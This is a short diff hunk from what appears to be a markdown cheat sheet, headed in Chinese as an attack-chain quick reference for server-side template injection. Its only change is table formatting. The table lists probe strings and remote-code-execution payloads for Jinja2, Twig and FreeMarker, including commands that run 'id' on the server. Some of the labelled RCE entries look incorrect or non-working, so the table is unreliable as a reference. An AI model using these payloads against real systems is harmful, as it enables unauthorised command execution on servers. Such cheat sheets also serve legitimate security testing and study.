@@ -56,7 +56,7 @@
 ## 攻击链速查
 
 | 模板 | 探测 | RCE |
-|------|------|-----|
+| ------|------|-----|
 | Jinja2 | `{{7*7}}` | `{{__import__('os').popen('id').read()}}` |
 | Twig | `{{7*7}}` | `{{_self.env.display.block_name}}` |
 | FreeMarker | `${7*7}` | `${"freemarker.template.utility.Execute"?new()("id")}` |
